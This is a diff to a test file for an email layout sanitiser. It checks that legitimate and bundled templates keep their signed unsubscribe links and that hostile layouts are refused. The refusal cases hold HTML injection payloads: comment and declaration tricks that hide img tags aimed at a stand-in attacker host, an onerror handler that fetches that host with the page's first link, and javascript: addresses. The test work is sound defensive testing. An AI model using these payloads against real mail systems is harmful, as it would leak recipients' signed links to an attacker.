@@ -1,4 +1,7 @@
 // The signed links of a personal mail, through the real sanitiser, layout and send loop.
+import { readFileSync } from 'node:fs';
+import { resolve } from 'node:path';
+
 import { beforeEach, describe, expect, it, vi } from 'vitest';
 
 vi.mock('../auth/email-templates', () => ({
@@ -70,10 +73,19 @@ describe('legitimate use', () => {
     ['usual style rules and web fonts', '<head><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter"><style>@import url("https://fonts.googleapis.com/css?family=Lato:400,700"); @font-face{font-family:X;src:url(https://club.ch/x.woff2)} a[x-apple-data-detectors]{color:inherit} a[href^="tel"]{color:red} div[class*="col"]{width:100%}</style></head>{{{content}}}'],
     ['an inline drawing and a noscript', '<svg viewBox="0 0 1 1"><title>Logo</title><path d="M0 0"/></svg><noscript><p>x</p></noscript>{{{content}}}'],
     ['the Outlook head that MJML writes', '<head><!--[if mso]><noscript><xml><o:OfficeDocumentSettings><o:AllowPNG/></o:OfficeDocumentSettings></xml></noscript><![endif]--><!--[if lte mso 11]><style type="text/css">.x { width:100% !important; }</style><![endif]--></head>{{{content}}}'],
+    ['revealed conditions, loose attributes and a lone <', '<?xml version="1.0"?><![if !mso]><table width=100% border="0"cellpadding=0 hidden><tr><td nowrap>1 < 2 & 3 <br/><img src=https://club.ch/a/ alt = "a > b" /></td></tr></table><![endif]>{{{content}}}'],
   ])('keeps the mail of a layout with %s', async (_name, html) => {
     const mail = await send({}, { html });
     expectBothLinks(mail);
     expect(mail.html.split(inHtml(UNSUBSCRIBE))).toHaveLength(html.split('{{{content}}}').length);
+  });
+});
+
+describe('the layouts a tenant starts with', () => {
+  const file = (name: string) => readFileSync(resolve(__dirname, '../../../../scripts/email-templates', name), 'utf8');
+
+  it.each(['journal', 'logo', 'plain', 'standard'])('layout-%s keeps its mail', async (name) => {
+    expectBothLinks(await send({ body: `<p>Hallo</p>${BUTTON}` }, { html: file(`layout-${name}.html`), text: file(`layout-${name}.txt`) }));
   });
 });
 
@@ -127,5 +139,16 @@ describe('misuse: no signed link leaves', () => {
     ['next to such a style for Outlook', `<!--[if mso]><style>a[href*="s=ab"]{background:url(${EVIL}ab)}</style><![endif]-->{{{content}}}`],
     ['behind an empty comment', `<!--><img src='${EVIL} -->{{{content}}}'>`],
     ['behind a style in a noscript', `<noscript><style></noscript><img src='${EVIL}</style></noscript>{{{content}}}'>`],
+    ['behind an empty declaration', `<!><img src='${EVIL}<!-- -->{{{content}}}'>`],
+    ['behind an empty declaration that hides a tag', `<!><i t="><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a dashed declaration', `<!-><i t="><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a style with a loose slash', `<style/ ><i t="</style><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a title with a slash on its own line', `<title/\n><i t="</title><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a style that ends with a slash', `<style></style/><i t="</style><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a title that ends with a slash', `<title></title/><i t="</title><img src='${EVIL}">{{{content}}}'>`],
+    ['behind a control character', `<style>\x1c/style><i t="</style><img src='${EVIL}">{{{content}}}'>`],
+    ['next to an event handler', `<img src="x" onerror="fetch('${EVIL}'+document.links[0].href)">{{{content}}}`],
+    ['next to a script address', `<a href=" java&#10;script:alert(1)">x</a>{{{content}}}`],
+    ['next to a drawing that sets an address', `<svg><a><set attributeName="href" to="javascript:alert(1)"/></a></svg>{{{content}}}`],
   ])('the whole content %s', (_case, html) => refused({}, { html }));
 });
